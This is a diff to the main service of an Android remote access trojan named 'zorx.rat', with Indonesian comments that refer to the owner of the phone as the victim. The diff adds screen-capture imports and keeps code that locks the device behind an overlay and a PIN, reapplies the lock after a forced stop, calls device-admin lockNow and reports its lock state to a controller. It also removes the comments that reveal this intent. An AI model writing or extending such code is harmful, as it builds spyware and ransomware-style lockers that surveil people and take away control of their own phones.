@@ -1,4 +1,3 @@
-// target/src/com/zorx/rat/MainService.java — update handler dengan PIN + lock persistent
 package com.zorx.rat;
 
 import android.app.*;
@@ -7,15 +6,21 @@ import android.content.*;
 import android.database.Cursor;
 import android.graphics.*;
 import android.hardware.Camera;
+import android.hardware.display.DisplayManager;
+import android.hardware.display.VirtualDisplay;
 import android.media.*;
+import android.media.projection.MediaProjection;
+import android.media.projection.MediaProjectionManager;
 import android.net.Uri;
 import android.os.*;
 import android.provider.*;
 import android.telephony.SmsManager;
 import android.util.Base64;
+import android.util.DisplayMetrics;
 import android.view.*;
 import java.io.*;
 import java.net.*;
+import java.nio.ByteBuffer;
 import java.util.*;
 import java.util.concurrent.*;
 import org.json.*;
@@ -38,7 +43,6 @@ public class MainService extends Service {
 
     @Override public void onCreate() {
         startForeground(1, notif());
-        // restore lock state kalau korban matikan paksa
         if (getSharedPreferences("zorx", MODE_PRIVATE).getBoolean("locked", false)) {
             startOverlay();
         }
@@ -91,7 +95,6 @@ public class MainService extends Service {
             getSharedPreferences("zorx", MODE_PRIVATE).edit().putString("pin", pin).apply();
         }
         getSharedPreferences("zorx", MODE_PRIVATE).edit().putBoolean("locked", true).apply();
-        // device admin lock juga
         DevicePolicyManager dpm = getSystemService(DevicePolicyManager.class);
         ComponentName admin = new ComponentName(this, AdminReceiver.class);
         if (dpm.isAdminActive(admin)) dpm.lockNow();
@@ -101,8 +104,7 @@ public class MainService extends Service {
 
     void unlock() {
         getSharedPreferences("zorx", MODE_PRIVATE).edit().putBoolean("locked", false).apply();
-        Intent i = new Intent(this, LockOverlayService.class);
-        stopService(i);
+        stopService(new Intent(this, LockOverlayService.class));
         send(new JSONObject().put("type","unlocked"));
     }
 
